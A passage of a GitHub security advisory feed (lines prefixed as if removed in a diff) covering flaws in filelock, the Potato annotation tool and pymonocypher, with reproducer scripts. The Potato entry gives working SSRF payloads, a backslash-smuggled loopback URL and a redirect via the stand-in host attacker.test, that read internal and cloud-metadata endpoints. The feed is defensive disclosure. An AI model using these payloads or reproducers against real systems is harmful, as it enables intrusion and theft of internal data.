-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>filelock</td>
-<td><code>&lt; 4.3.0</code></td>
-<td><code>4.3.0</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="impact">Impact</h2>
-<p>On Windows, a process with read access to strict-lock claims can cause <code>StrictSoftFileLock.release()</code> to fail. A published claim can continue blocking later acquisitions after the reader closes its handle. The handle behavior was confirmed on Windows 11.</p>
-<h2 id="affected-version-and-mitigation">Affected version and mitigation</h2>
-<p>The confirmed affected release is filelock 4.2.12. Upgrade to 4.3.0 or later.</p>
-<p>The lock now retains the handles needed to withdraw its public claims. Release can still wait for Windows or report a cleanup failure. Restrict read access to participating accounts. On an affected version, the original holder can retry release after the reader closes its handle. <a href="https://github.com/tox-dev/filelock/pull/989">Fix in PR #989</a>.</p>
-<h2 id="credits">Credits</h2>
-<p>OSS Scanner: ANT-2026-FZQZV3HB.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-qhq2-c99f-cqjv">https://github.com/tox-dev/filelock/security/advisories/GHSA-qhq2-c99f-cqjv</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144404">https://nvd.nist.gov/vuln/detail/CVE-2026-144404</a></li>
-<li><a href="https://github.com/tox-dev/filelock/pull/989">https://github.com/tox-dev/filelock/pull/989</a></li>
-<li><a href="https://github.com/tox-dev/filelock/commit/51978e4a4bf433ec6c2d21b1b95baf9547f43b91">https://github.com/tox-dev/filelock/commit/51978e4a4bf433ec6c2d21b1b95baf9547f43b91</a></li>
-<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-qhq2-c99f-cqjv">https://github.com/advisories/GHSA-qhq2-c99f-cqjv</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-qhq2-c99f-cqjv</uri>
-        </author>
-        <category label="severity" term="LOW"/>
-        <published>2026-12-04T22:18:54.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[filelock] FileLock on Unix lets two processes hold one lock after another user removes the lock file]]></title>
-        <id>https://github.com/advisories/GHSA-386w-3w6q-9c53</id>
-        <link href="https://github.com/advisories/GHSA-386w-3w6q-9c53"/>
-        <updated>2026-12-04T22:16:18.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>filelock</td>
-<td><code>&gt;= 3.13.2, &lt;= 4.2.11</code></td>
-<td><code>4.2.12</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="summary">Summary</h2>
-<p>On Unix, <code>FileLock</code> locks a regular file that already exists at the lock path, including one another local account created. Under a sticky directory such as <code>/tmp</code> that account owns the file and may remove it while a process holds the lock. The next process to acquire the lock creates and locks a new file at the same path, so two processes hold the same exclusive lock.</p>
-<p><a href="https://github.com/oss-security-shopify">oss-security-shopify</a> reported this through private vulnerability reporting as <code>GHSA-386w-3w6q-9c53</code>, received on 17 November 2026.</p>
-<h2 id="affected-area">Affected area</h2>
-<p>Acquisition of the native Unix lock, <code>UnixFileLock</code>, which <code>FileLock</code> names where <code>fcntl</code> is available.</p>
-<h2 id="attacker-controlled-input">Attacker-controlled input</h2>
-<p>Another local account must be able to create the lock file before the victim does, in a sticky directory both can write, and must know or guess the lock path. It does not need access to the resource the lock protects, and it does not need to win a race: it removes the file at any time during a hold.</p>
-<h2 id="affected-code">Affected code</h2>
-<p>In 4.2.11, <a href="https://github.com/tox-dev/filelock/blob/554c37b565dba0e0a5a92e4064cefc057a309da4/src/filelock/_unix.py#L127-L152"><code>_open_lock_file</code></a> opens an existing file when the exclusive create fails, and <a href="https://github.com/tox-dev/filelock/blob/554c37b565dba0e0a5a92e4064cefc057a309da4/src/filelock/_unix.py#L178-L185"><code>_finalize_locked_fd</code></a> records the hold after checking only that the file still has a link.</p>
-<h2 id="mechanism">Mechanism</h2>
-<ol>
-<li>The attacker creates the lock file with mode <code>0666</code> in a sticky directory.</li>
-<li>The victim's exclusive create fails with <code>EEXIST</code>, or with <code>EACCES</code> where the kernel protects files in sticky directories (<a href="https://www.kernel.org/doc/html/latest/admin-guide/sysctl/fs.html#protected-regular"><code>fs.protected_regular</code></a>). Both paths reach <code>_open_existing_lock_file</code>, which opens the attacker's file without <code>O_CREAT</code>. <a href="https://github.com/tox-dev/filelock/pull/317">#317</a> added the <code>EACCES</code> path in 3.13.2.</li>
-<li>The victim takes <a href="https://man7.org/linux/man-pages/man2/flock.2.html"><code>flock</code></a> on that file. <code>_finalize_locked_fd</code> sees <code>st_nlink == 1</code> and records the hold. Nothing compares <code>st_uid</code> with the caller's user ID.</li>
-<li>The attacker unlinks the file. The sticky bit lets a file's owner remove it (<a href="https://man7.org/linux/man-pages/man2/unlink.2.html"><code>unlink(2)</code></a>, <code>EPERM</code>). The victim's <code>flock</code> stays on the unlinked inode.</li>
-<li>A second process creates a new file at the path with <code>O_CREAT | O_EXCL</code>, takes <code>flock</code> on the new inode and enters the protected section while the first is still in it.</li>
-</ol>
-<p>Out of scope: a lock file the caller created, which other accounts cannot remove under a sticky directory; a directory without the sticky bit that other accounts can write, where any of them can remove any file (<a href="https://py-filelock.readthedocs.io/en/latest/concepts.html#the-directory-boundary">the directory boundary</a>); Windows; the soft locks, which already refuse a coordination directory of another account.</p>
-<h2 id="reproduction-and-evidence">Reproduction and evidence</h2>
-<p>Run on Linux 7.3.3 (Fedora 45) in a user namespace that maps three user IDs: 1001 as the attacker and 1002 for both victim processes. Each victim holds the lock for 4 seconds and waits at most 2 seconds for it.</p>
-<p>Control, 4.2.11, the attacker leaves the file in place. The second process times out:</p>
-<pre><code class="language-text">lock file: owner uid 1001, mode 666
-directory: mode 1777
-first entered 10:57:44
-filelock._error.Timeout: The file lock '/mnt/shared/app.lock' could not be acquired.
-second exit status: 1
-first left 10:57:48
-</code></pre>
-<p>4.2.11 (commit <code>554c37b5</code>), the attacker removes the file 1.5 seconds into the first hold. Both processes are inside from 10:47:01 to 10:47:04:</p>
-<pre><code class="language-text">lock file: owner uid 1001, mode 666
-directory: mode 1777
-first entered 10:47:00
-uid 1001 removed the lock file
-second entered 10:47:01
-first left 10:47:04
-second left 10:47:05
-second exit status: 0
-</code></pre>
-<p>3.13.1, the release before #317, refuses the file, so the first process never holds it:</p>
-<pre><code class="language-text">PermissionError: [Errno 13] Permission denied: '/mnt/shared/app.lock'
-</code></pre>
-<p>With the fix (commit <code>4536f7da</code>), the first process is refused:</p>
-<pre><code class="language-text">PermissionError: [Errno 13] lock file belongs to uid 1001, not to this process's account or the directory's owner: '/mnt/shared/app.lock'
-</code></pre>
-<h2 id="attack-sequence">Attack sequence</h2>
-<pre><code class="language-mermaid">sequenceDiagram
-    participant A as Attacker (uid 1001)
-    participant P as /tmp/app.lock
-    participant V1 as Victim process 1
-    participant V2 as Victim process 2
-    A-&gt;&gt;P: create file, mode 0666
-    V1-&gt;&gt;+P: open existing file, flock inode 1
-    P--&gt;&gt;V1: lock held
-    rect rgb(255, 214, 214)
-    A-&gt;&gt;P: unlink (owner under sticky directory)
-    V2-&gt;&gt;+P: O_CREAT | O_EXCL creates inode 2, flock
-    P--&gt;&gt;V2: lock held while process 1 still holds inode 1
-    end
-    deactivate P
-    deactivate P
-    rect rgb(216, 243, 220)
-    V1-&gt;&gt;P: fixed: fstat shows another owner
-    P--&gt;&gt;V1: PermissionError, no hold
-    end
-</code></pre>
-<h2 id="reproducer-files">Reproducer files</h2>
-<p>Written for this advisory; the report's cross-account steps were not run by the reporter. Install the release to test into a directory, then run from the directory holding both files. It needs <code>unshare</code> with subordinate user IDs and no root:</p>
-<pre><code class="language-text">uv pip install --target site "filelock==4.2.11"
-unshare --map-auto --map-root-user --setgroups allow -m sh run.sh "$PWD/site" "$PWD/holder.py" unlink
-</code></pre>
-<p>Pass <code>control</code> in place of <code>unlink</code> to leave the file in place.</p>
-<p><strong><code>holder.py</code></strong></p>
-<pre><code class="language-python">import sys
-import time
-
-from filelock import FileLock
-
-with FileLock(sys.argv[2], timeout=float(sys.argv[3])):
-    print(sys.argv[1], "entered", time.strftime("%X"), flush=True)
-    time.sleep(4)
-print(sys.argv[1], "left", time.strftime("%X"), flush=True)
-</code></pre>
-<p><strong><code>run.sh</code></strong></p>
-<pre><code class="language-sh"># usage: unshare --map-auto --map-root-user --setgroups allow -m sh run.sh &lt;site-dir with filelock&gt; &lt;holder.py&gt; control|unlink
-set -u
-mount -t tmpfs tmpfs /mnt
-cp -r "$1" /mnt/site; cp "$2" /mnt/holder.py; chmod -R a+rX /mnt
-mkdir /mnt/shared; chmod 1777 /mnt/shared
-lock=/mnt/shared/app.lock
-as() { uid=$1; shift; setpriv --reuid "$uid" --regid "$uid" --clear-groups "$@"; }
-hold() { as 1002 env PYTHONPATH=/mnt/site PYTHONDONTWRITEBYTECODE=1 python3 /mnt/holder.py "$1" "$lock" 2; }
-as 1001 sh -c "umask 000; : &gt; $lock"
-stat -c 'lock file: owner uid %u, mode %a' "$lock"; stat -c 'directory: mode %a' /mnt/shared
-hold first &amp;
-sleep 1.5
-if [ "$3" = unlink ]; then as 1001 rm "$lock" &amp;&amp; echo "uid 1001 removed the lock file"; fi
-hold second; echo "second exit status: $?"
-wait
-</code></pre>
-<h2 id="impact">Impact</h2>
-<p>Two cooperating processes run the protected section at the same time, so whatever the application guards with the lock can be written twice or left inconsistent. The attacker gains no access to that resource and no code execution. What the overlap costs depends on the application and is not established here.</p>
-<p>Reproducibility: moderate. The steps are deterministic and need no race, but they need a second local account and a lock path in a sticky directory that the attacker creates first.</p>
-<p>Real-world exposure: niche. Most applications keep locks in a directory only their own account writes. A lock at a fixed path in <code>/tmp</code> on a host with other local accounts is the exposed setup, and the documentation named <code>/tmp</code> as a suitable sticky directory.</p>
-<p>Severity: 2.5 (Low), <code>CVSS:3.1/AV:L/AC:H/PR:L/UI:N/S:U/C:N/I:L/A:N</code>.</p>
-<ul>
-<li><code>AV:L</code>: the attacker needs a local account on the host.</li>
-<li><code>AC:H</code>: the attack depends on conditions the attacker does not control. The application must keep its lock at a predictable path in a shared sticky directory, and the attacker must create the file before any victim does.</li>
-<li><code>PR:L</code>: an unprivileged account suffices.</li>
-<li><code>UI:N</code>: no user action is needed.</li>
-<li><code>S:U</code>: the effect stays within the application using the lock.</li>
-<li><code>C:N</code>: nothing is disclosed.</li>
-<li><code>I:L</code>: the overlap can corrupt what the lock guards, but the attacker does not choose what is written. The evidence does not show more, so the lower value applies.</li>
-<li><code>A:N</code>: before this flaw the same attacker could already delay victims by holding the lock.</li>
-</ul>
-<h2 id="versions-tested">Versions tested</h2>
-<p>Reproduced on 3.13.2, 3.20.3, 4.0.0 and 4.2.11. Not reproduced on 3.13.1, which raises <code>PermissionError</code>. Releases between those tested were not run.</p>
-<p><a href="https://github.com/tox-dev/filelock/pull/968">PR #968</a> makes <code>UnixFileLock</code> raise <code>PermissionError</code> for a lock file under a sticky directory that belongs to neither the caller's account nor the directory's owner. The check runs on the opened file once the lock is taken, and it is the rule <code>StrictSoftFileLock</code> and <code>SoftReadWriteLock</code> already apply to their coordination directories.</p>
-<h2 id="known-mitigation">Known mitigation</h2>
-<p>Keep the lock file in a directory that only the accounts using the lock can write. Where the lock has to live in a shared sticky directory, have the directory's owner create the file before any other account can.</p>
-<h2 id="affected-release">Affected release</h2>
-<ul>
-<li><input checked="" disabled="" type="checkbox"> 4.2.11</li>
-<li><input checked="" disabled="" type="checkbox"> 4.0.0</li>
-<li><input checked="" disabled="" type="checkbox"> 3.20.3</li>
-<li><input checked="" disabled="" type="checkbox"> 3.13.2</li>
-<li><input disabled="" type="checkbox"> 3.13.1</li>
-</ul>
-<h2 id="credits">Credits</h2>
-<p><a href="https://github.com/oss-security-shopify">oss-security-shopify</a>, <code>GHSA-386w-3w6q-9c53</code>.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-386w-3w6q-9c53">https://github.com/tox-dev/filelock/security/advisories/GHSA-386w-3w6q-9c53</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144405">https://nvd.nist.gov/vuln/detail/CVE-2026-144405</a></li>
-<li><a href="https://github.com/tox-dev/filelock/pull/968">https://github.com/tox-dev/filelock/pull/968</a></li>
-<li><a href="https://github.com/tox-dev/filelock/commit/571eb998ea65c1cdd54157c70e4c592e6ac3cd04">https://github.com/tox-dev/filelock/commit/571eb998ea65c1cdd54157c70e4c592e6ac3cd04</a></li>
-<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.2.12">https://github.com/tox-dev/filelock/releases/tag/4.2.12</a></li>
-<li><a href="https://github.com/advisories/GHSA-386w-3w6q-9c53">https://github.com/advisories/GHSA-386w-3w6q-9c53</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-386w-3w6q-9c53</uri>
-        </author>
-        <category label="severity" term="LOW"/>
-        <published>2026-12-04T22:16:18.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[potato-annotation] Potato: SSRF protection in /api/web_agent/proxy can be bypassed with a redirect or a backslash in the URL]]></title>
-        <id>https://github.com/advisories/GHSA-hh7f-fmp2-c679</id>
-        <link href="https://github.com/advisories/GHSA-hh7f-fmp2-c679"/>
-        <updated>2026-12-04T21:52:03.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>potato-annotation</td>
-<td><code>&gt;= 2.4.0, &lt;= 2.14.0</code></td>
-<td><code>2.14.1</code></td>
-</tr>
-</tbody>
-</table>
-<h3 id="summary">Summary</h3>
-<p>When a task config uses the <code>web_agent_trace</code> or <code>web_agent_recorder</code> display type, Potato registers a web proxy at <code>/api/web_agent/proxy/&lt;url&gt;</code> for logged-in annotators. The proxy is meant to refuse private and loopback addresses, and it does return 403 for <code>http://127.0.0.1:8080/</code>. Two kinds of input get past that check, and the proxy returns the internal response to the caller:</p>
-<ol>
-<li>A public URL that answers with a redirect to an internal address. The hostname is checked once and <code>requests</code> follows the redirect.</li>
-<li>A URL like <code>http://127.0.0.1:8080\@x.invalid/../latest/meta-data/iam</code>. The check resolves <code>x.invalid</code>, the lookup fails, and the check allows it. <code>requests</code> then connects to <code>127.0.0.1:8080</code> and requests <code>/latest/meta-data/iam</code>.</li>
-</ol>
-<p>GHSA-9394 fixed <code>/api/audio/proxy</code> by moving it to <code>server_utils/url_guard.fetch</code>, but the web proxy still uses its own validator. The <code>url_guard.py</code> module docstring already notes that this validator allows names it cannot resolve and does not check redirects.</p>
-<h3 id="details">Details</h3>
-<p>Code references are to 2.14.0. <code>potato/web_proxy.py</code> on master has the same git blob (53d0c48) as the 2.14.0 tag.</p>
-<ul>
-<li>The blueprint is registered when a config has an <code>instance_display</code> field of type <code>web_agent_trace</code> or <code>web_agent_recorder</code> (<code>flask_server.py:5916-5933</code>). The example <code>examples/agent-traces/web-agent-review/config.yaml</code> does this.</li>
-<li><code>proxy()</code> requires a logged-in session or a proxy token (<code>web_proxy.py:134-136</code>). <code>user_config.allow_all_users</code> defaults to true, so while open enrolment stays on and local registration is allowed (it is refused in SSO-only setups), anyone who can reach the site can register an annotator account with <code>POST /register</code>.</li>
-<li><code>_validate_url</code> (<code>web_proxy.py:106-122</code>) takes <code>urlparse(url).hostname</code> and passes it to <code>_is_private_ip</code> (<code>:80-103</code>). That function calls <code>getaddrinfo</code> once and returns "not private" on <code>socket.gaierror</code> (<code>:99-101</code>).</li>
-<li>The fetch is <code>requests.get(target_url, ..., allow_redirects=True)</code> (<code>:177-183</code>). The body is returned for every content type (<code>:189-203</code>).</li>
-</ul>
-<p>Redirect: only the first URL is checked. A 302 from an allowed host to <code>http://127.0.0.1:...</code> or <code>http://169.254.169.254/...</code> is followed without another check.</p>
-<p>Backslash: <code>urllib.parse.urlparse</code> ends the authority only at <code>/</code>, <code>?</code> or <code>#</code>, so for <code>http://127.0.0.1:8080\@x.invalid/...</code> the hostname it reports is <code>x.invalid</code>. That name does not resolve, so the check passes. urllib3, which <code>requests</code> uses, ends the authority at the backslash, so the connection goes to <code>127.0.0.1:8080</code>. urllib3 also removes dot segments, so <code>\@x.invalid/../latest/meta-data/iam</code> becomes the path <code>/latest/meta-data/iam</code>. No attacker server is needed for this variant.</p>
-<p><code>/api/web_agent/check_frameable</code> uses the same validator with <code>requests.head(..., allow_redirects=True)</code> (<code>:233-274</code>). It returns no body, and I have not tested it.</p>
-<h3 id="poc">PoC</h3>
-<p>Tested on potato-annotation 2.14.0 and 2.4.0, each installed with pip from PyPI into a clean venv (Python 3.12.16, requests 2.34.2, urllib3 2.8.0). Each run used a fresh container with no network. The internal target is a small HTTP server bound to <code>127.0.0.1:8080</code> on the potato host. The potato server runs a copy of <code>examples/agent-traces/web-agent-review/config.yaml</code> (which sets <code>allow_all_users: true</code>).</p>
-<pre><code>anonymous, no session: direct internal                     -&gt; HTTP 302  (redirect to /login)
-self-registered annotator 'mallory_nodns_1795794814': HTTP 200, session cookie set: True
-annotator: direct http://127.0.0.1:8080/ (control)         -&gt; HTTP 403  ...Requests to private/internal addresses are not allowed.
-annotator: http://127.0.0.1:8080\@x.invalid/...            -&gt; HTTP 200  INTERNAL-ONLY-SECRET token=s3cr3t-6f1c path=/%5C@x.invalid/latest/meta-data/
-annotator: http://127.0.0.1:8080\@x.invalid/../latest/...  -&gt; HTTP 200  INTERNAL-ONLY-SECRET token=s3cr3t-6f1c path=/latest/meta-data/iam
-</code></pre>
-<p>Requests sent (the backslash is sent as <code>%5C</code>, the <code>..</code> as <code>%2E%2E</code>):</p>
-<pre><code>POST /register                          email=mallory&amp;pass=...
-GET  /api/web_agent/proxy/http://127.0.0.1:8080%5C@x.invalid/%2E%2E/latest/meta-data/iam
-</code></pre>
-<p>For the redirect variant the container has no public addresses, so the test launcher makes the single name <code>attacker.test</code> resolve to a public IP and routes that IP to a local server that returns <code>302 Location: http://127.0.0.1:8080/latest/meta-data/</code>. Potato's code is not modified; the redirect is followed by <code>requests</code> inside the unmodified proxy:</p>
-<pre><code>annotator: direct http://127.0.0.1:8080/ (control)         -&gt; HTTP 403  ...
-[attacker.test] got /r -&gt; 302 http://127.0.0.1:8080/latest/meta-data/
-annotator: http://attacker.test/r (302 to internal)        -&gt; HTTP 200  INTERNAL-ONLY-SECRET token=s3cr3t-6f1c path=/latest/meta-data/
-</code></pre>
-<p>Both variants give the same result on 2.4.0. 2.3.0 does not contain <code>web_proxy.py</code>; releases between 2.4.0 and 2.14.0 were not run, but the validator and <code>allow_redirects=True</code> are the same in the tags I read (v2.4.0, v2.13.1, v2.14.0). The driver and launcher scripts are available on request.</p>
-<h3 id="impact">Impact</h3>
-<p>On a deployment that enables the web agent display types, any annotator account can make the Potato server send GET requests to loopback and internal addresses and read the responses. With open enrolment, that means anyone who can reach the site. What this exposes depends on what the server can reach, for example local admin interfaces or internal HTTP APIs, and on a cloud host possibly the instance metadata service. I only read a test service, so the score uses C:L. If a reachable internal service returns credentials or other sensitive data, C:H (6.5) would fit better.</p>
-<h3 id="suggested-fix">Suggested fix</h3>
-<p>One option is to fetch through <code>potato.server_utils.url_guard.fetch</code> in <code>proxy()</code>. Per its docstring and the code in <code>fetch()</code>, <code>url_guard</code> fails closed on unresolvable names, connects to the address it validated, and checks every redirect hop. It rebuilds the URL from the validated address, which should also cover the backslash case. <code>check_frameable()</code> needs the same per-hop handling; <code>fetch()</code> issues GET, so keeping a HEAD request there needs a small addition, and calling only <code>url_guard.validate_url</code> would leave <code>allow_redirects=True</code> in place. A regression test could assert that <code>http://127.0.0.1:&lt;port&gt;\@x.invalid/</code> and a redirect to <code>127.0.0.1</code> are rejected and that the internal listener receives no request.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/davidjurgens/potato/security/advisories/GHSA-hh7f-fmp2-c679">https://github.com/davidjurgens/potato/security/advisories/GHSA-hh7f-fmp2-c679</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-141557">https://nvd.nist.gov/vuln/detail/CVE-2026-141557</a></li>
-<li><a href="https://github.com/davidjurgens/potato/commit/4e6f4d8c4a2160cdea6cafe0c0ec58badc4ce18d">https://github.com/davidjurgens/potato/commit/4e6f4d8c4a2160cdea6cafe0c0ec58badc4ce18d</a></li>
-<li><a href="https://github.com/davidjurgens/potato/releases/tag/v2.14.1">https://github.com/davidjurgens/potato/releases/tag/v2.14.1</a></li>
-<li><a href="https://github.com/advisories/GHSA-hh7f-fmp2-c679">https://github.com/advisories/GHSA-hh7f-fmp2-c679</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-hh7f-fmp2-c679</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-04T21:51:09.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[pymonocypher] pymonocypher: argon2i_32 can overflow the heap on 32-bit builds when nb_blocks >= 2**22 (work area size wraps)]]></title>
-        <id>https://github.com/advisories/GHSA-q7gf-2v9f-xq2p</id>
-        <link href="https://github.com/advisories/GHSA-q7gf-2v9f-xq2p"/>
-        <updated>2026-12-04T21:52:01.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>pymonocypher</td>
-<td><code>&gt;= 4.0.2.4, &lt; 4.0.3.6</code></td>
-<td><code>4.0.3.6</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="summary">Summary</h2>
-<p>On builds where <code>size_t</code> is 32 bits, <code>argon2i_32()</code> computes the size of the Argon2 work area as <code>nb_blocks * 1024</code> in <code>size_t</code>, and the product wraps for <code>nb_blocks &gt;= 2**22</code>. <code>malloc</code> is then asked for a much smaller buffer (8 KiB for <code>nb_blocks = 2**22 + 8</code>), while <code>crypto_argon2()</code> still fills about <code>nb_blocks</code> blocks of 1 KiB (it rounds the count down to a multiple of 4). Whenever that small allocation succeeds, the result is a heap buffer overflow (write). The three such cases I ran ended in a segmentation fault, where a caller would expect <code>MemoryError</code>. For some values the wrapped size is itself too large (for example <code>nb_blocks = 2**32 - 1</code>); then <code>malloc</code> fails and the call raises <code>MemoryError</code>.</p>
-<p>The scope is narrow:</p>
-<ul>
-<li>Only 32-bit builds are affected. Every wheel on PyPI for the affected releases is 64-bit, and there the product cannot wrap. A 32-bit build comes from the sdist (for example on i386 or armhf) or from piwheels, which publishes <code>linux_armv6l</code> and <code>linux_armv7l</code> wheels for the affected releases.</li>
-<li><code>nb_blocks</code> is normally a constant chosen by the developer, and a request for 4 GiB or more cannot succeed on a 32-bit platform anyway. An application is exposed only if it passes an <code>nb_blocks</code> value that it does not control (for example a cost parameter read from a stored record or a file header) without capping it below <code>2**22</code>. I did not find a public project that does this. Without such a caller this is a robustness fix, and the severity below is conditional on one existing.</li>
-</ul>
-<p>GHSA-8f95-v3jq-cj86 was about the same buffer and the same parameter. It covered <code>nb_blocks &lt; 8</code>; this report covers large values. The lower-bound check added for that advisory (90ff5b1) and the <code>NULL</code> check added in 4.0.3.2 (e6b933a) are both present in 4.0.3.5, and neither covers the multiplication.</p>
-<h2 id="affected-versions">Affected versions</h2>
-<p>Everything was run on linux/386 (Docker image <code>i386/python:3.12</code>: CPython 3.12.16, GCC 14.2.0, glibc 2.41, 32-bit userland on an x86_64 kernel). Each release was built from its PyPI sdist with <code>pip install --no-binary pymonocypher pymonocypher==&lt;version&gt;</code>. The call is <code>argon2i_32(2**22 + 8, 1, b'password', b'somesalt')</code>.</p>
-<table>
-<thead>
-<tr>
-<th>Version</th>
-<th>How checked</th>
-<th>Result</th>
-</tr>
-</thead>
-<tbody><tr>
-<td>4.0.3.5 (latest release, sdist sha256 <code>b6f96c4fa56212a7c13aee8fc27a89d7531b622ce8aabbd6e82a9d2e93071d71</code>)</td>
-<td>run, plain and ASan builds</td>
-<td>SIGSEGV; ASan: heap-buffer-overflow, WRITE</td>
-</tr>
-<tr>
-<td><code>main</code> at fca8485 (4.0.3.6, unreleased)</td>
-<td>run</td>
-<td>SIGSEGV</td>
-</tr>
-<tr>
-<td>4.0.3.4, 4.0.3.2, 4.0.2.8</td>
-<td>run</td>
-<td>SIGSEGV</td>
-</tr>
-<tr>
-<td>4.0.2.4</td>
-<td>run, plain and ASan builds</td>
-<td>SIGSEGV; ASan: heap-buffer-overflow, WRITE</td>
-</tr>
-<tr>
-<td>4.0.3.3, 4.0.3.1, 4.0.3.0, 4.0.2.7, 4.0.2.6, 4.0.2.5</td>
-<td>source only, not run</td>
-<td>same allocation line in the tag</td>
-</tr>
-<tr>
-<td>4.0.2.3, 4.0.2.2, 4.0.2.1</td>
-<td>run</td>
-<td>not reachable: <code>argon2i_32</code> raises <code>AttributeError: 'dict' object has no attribute 'nb_block'</code> for every input</td>
-</tr>
-<tr>
-<td>3.1.3.6</td>
-<td>run</td>
-<td>not affected: <code>OverflowError</code></td>
-</tr>
-</tbody></table>
-<p>That gives <code>&gt;= 4.0.2.4, &lt;= 4.0.3.5</code>. The casts arrived in 3851366 (4.0.2.2). Before that the line was <code>malloc(nb_blocks * 1024)</code>, which multiplies Python integers and raises <code>OverflowError</code> when the result does not fit <code>size_t</code>, as 3.1.3.6 still does. ASan confirms the out-of-bounds write on 4.0.3.5 and 4.0.2.4. For the other versions I ran, the evidence is the SIGSEGV together with the identical allocation line.</p>
-<p>64-bit builds are not affected: <code>nb_blocks</code> is at most <code>2**32 - 1</code>, so the product fits.</p>
-<p>It was not run a 32-bit ARM build. The piwheels wheel <code>pymonocypher-4.0.3.5-cp313-cp313-linux_armv7l.whl</code> (sha256 <code>3196726fa0ec746d77111c836d04d26a034ab5b2b0564ff3a5775b7fb7e2291b</code>) was the only thing looked at in a disassembler: the extension is a 32-bit ARM ELF, and <code>argon2i_32</code> has <code>lsl r0, r0, #10</code> directly before <code>bl malloc</code>.</p>
-<h2 id="root-cause">Root cause</h2>
-<p><code>c_monocypher.pyx</code> at fca8485 (the file differs from the v4.0.3.5 tag only in the version string):</p>
-<pre><code class="language-cython">418:    config.nb_blocks = nb_blocks
-422:    if config.nb_blocks &lt; (config.nb_lanes * 8):
-423:       raise ValueError(f'nb_blocks must be &gt;= {config.nb_lanes * 8}, got {config.nb_blocks}')
-438:    work_area = malloc((&lt;size_t&gt; nb_blocks) * (&lt;size_t&gt; 1024))
-439:    if work_area == NULL:
-440:        raise MemoryError('argon2i_32 work_area allocation failed')
-443:        crypto_argon2(hash, &lt;uint32_t&gt; len(hash), work_area, config, inputs, extras)
-</code></pre>
-<p>The sdist ships the generated C instead of the <code>.pyx</code>. In the 4.0.3.5 sdist the allocation is <code>c_monocypher.c:8012-8013</code>:</p>
-<pre><code class="language-c">  __pyx_t_6 = __Pyx_PyLong_As_size_t(__pyx_v_nb_blocks); if (unlikely((__pyx_t_6 == (size_t)-1) &amp;&amp; PyErr_Occurred())) __PYX_ERR(0, 438, __pyx_L1_error)
-  __pyx_v_work_area = malloc((((size_t)__pyx_t_6) * ((size_t)0x400)));
-</code></pre>
-<p>Line 418 accepts any <code>nb_blocks</code> up to <code>2**32 - 1</code>, and line 422 is the only range check on the block count. With a 32-bit <code>size_t</code> the allocation at line 438 is <code>(nb_blocks * 1024) mod 2**32</code> bytes:</p>
-<table>
-<thead>
-<tr>
-<th><code>nb_blocks</code></th>
-<th><code>malloc</code> argument</th>
-<th>Result on 4.0.3.5 (glibc 2.41)</th>
-</tr>
-</thead>
-<tbody><tr>
-<td><code>2**22 - 1</code></td>
-<td>4 GiB - 1 KiB, no wrap</td>
-<td><code>malloc</code> fails, <code>MemoryError</code></td>
-</tr>
-<tr>
-<td><code>2**22</code></td>
-<td>0</td>
-<td><code>malloc(0)</code> returns a pointer, overflow from the first block</td>
-</tr>
-<tr>
-<td><code>2**22 + 8</code></td>
-<td>8 KiB</td>
-<td>overflow from block 8</td>
-</tr>
-<tr>
-<td><code>2**23 + 100</code></td>
-<td>100 KiB</td>
-<td>overflow from block 100</td>
-</tr>
-<tr>
-<td><code>2**32 - 1</code></td>
-<td>4 GiB - 1 KiB after the wrap</td>
-<td><code>malloc</code> fails, <code>MemoryError</code></td>
-</tr>
-</tbody></table>
-<p><code>crypto_argon2</code> rounds <code>config.nb_blocks</code> down to a multiple of 4 and treats <code>work_area</code> as that many blocks of 1024 bytes (<code>monocypher.c:754-759</code>). It fills them in ascending order: blocks 0 and 1 at <code>monocypher.c:783</code>, the rest at <code>monocypher.c:890</code>. ASan stops at the first write past the allocation. Without ASan each of the three overflow cases ended in SIGSEGV.</p>
-<h2 id="reproduction">Reproduction</h2>
-<p>The PoC is local and only calls <code>argon2i_32</code>. Each case runs in a subprocess so that a crash does not stop the script. On a 64-bit build it runs the two controls and skips the rest, because there the large cases would really allocate 4 GiB or more.</p>
-<p><code>poc.py</code>:</p>
-<pre><code class="language-python">"""pymonocypher argon2i_32: work-area size wraps when size_t is 32 bits.
-
-Each case runs in a fresh subprocess so that a crash does not stop the script.
-On a 64-bit build only the controls run: there the product nb_blocks * 1024 is
-exact and the large cases would really allocate 4 GiB or more.
